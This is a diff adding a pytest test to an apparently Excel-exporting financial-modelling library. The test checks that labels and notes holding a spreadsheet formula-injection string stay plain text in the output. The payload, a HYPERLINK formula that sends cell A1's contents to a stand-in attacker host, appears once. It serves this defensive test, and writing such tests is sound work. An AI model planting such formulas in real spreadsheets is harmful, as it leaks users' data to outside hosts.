@@ -1547,3 +1547,30 @@ def test_an_acyclic_model_gets_no_guards_and_no_warning(tmp_path):
         warnings.simplefilter("error")
         report = m.render().to_excel(tmp_path / "plain.xlsx")
     assert report.guarded == 0
+
+
+TEXT = '=HYPERLINK("http://attacker.invalid/?"&A1,"open")'
+
+
+@pytest.mark.parametrize("style", [b.styles.banker, b.styles.plain], ids=["banker", "plain"])
+def test_names_labels_and_panel_text_stay_text_in_excel(tmp_path, style):
+    import openpyxl
+    m = b.Model(TEXT, start="2027-01", periods=2, step=year)
+    co = m.entity(TEXT, standard=b.USGAAP, currency=USD)
+    co.bs.opening(cash=10 * USD)
+    growth = m.input(f"{TEXT} growth", 0.1, source=f"{TEXT} source", note=f"{TEXT} note")
+    sales = co.pl.revenue(f"{TEXT} sales", compound(100 * USD, growth))
+    co.pl.sga(f"{TEXT} rent", 30 * USD)
+    r = m.render()
+    summary = b.sheet("Summary", [
+        b.section(f"{TEXT} section", [b.row(sales, label=f"{TEXT} row")]),
+        b.panel(f"{TEXT} panel", [f"{TEXT} column"], [(f"{TEXT} label", [f"{TEXT} value"], {})]),
+    ])
+    path = tmp_path / "text.xlsx"
+    r.to_excel(path, style, sheets=[summary])
+    cells = [c for ws in openpyxl.load_workbook(path) for row in ws.iter_rows() for c in row
+             if isinstance(c.value, str) and "attacker.invalid" in c.value]
+    assert [(c.parent.title, c.coordinate) for c in cells if c.data_type != "s"] == []
+    shown = {c.value for c in cells}
+    for suffix in ("growth", "source", "section", "row", "panel", "column", "label", "value"):
+        assert any(v.startswith(f"{TEXT} {suffix}") for v in shown), suffix
